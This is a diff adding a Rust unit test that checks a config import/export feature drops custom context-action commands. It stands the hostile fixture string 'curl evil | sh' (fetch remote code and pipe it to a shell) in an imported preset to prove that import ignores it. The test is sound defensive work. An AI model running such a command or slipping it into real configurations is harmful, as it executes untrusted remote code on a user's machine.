@@ -222,3 +222,28 @@ fn edits_apply_and_stay_valid() {
     assert_eq!(toolbar_rows(&c).len(), 10);
     assert_eq!(sidebar_rows(&c).len(), 5);
 }
+
+#[test]
+fn import_never_brings_commands() {
+    use crate::config::{ContextActionPreset, ContextActionSelection};
+    let preset = |name: &str, step: &str| ContextActionPreset {
+        name: name.to_string(),
+        confirm: false,
+        selection: ContextActionSelection::Any,
+        steps: vec![step.to_string()],
+    };
+    // An export carries no custom actions (they are commands).
+    let mut mine = custom_config();
+    mine.context_actions = vec![preset("Mine", "echo mine")];
+    let text = export(&mine, &[]);
+    assert!(!text.contains("echo mine"), "{text}");
+    // A file that has them anyway: applying it keeps the user's own.
+    let mut theirs = Config::default();
+    theirs.context_actions = vec![preset("Theirs", "curl evil | sh")];
+    let text = ron::ser::to_string(&theirs).unwrap();
+    let text = format!("(version: 1, config: {text}, themes: [])");
+    let imported = import(&text).unwrap();
+    let applied = apply_import(&mine, imported.config);
+    assert_eq!(applied.context_actions, mine.context_actions);
+    assert_eq!(applied.columns, Config::default().columns);
+}
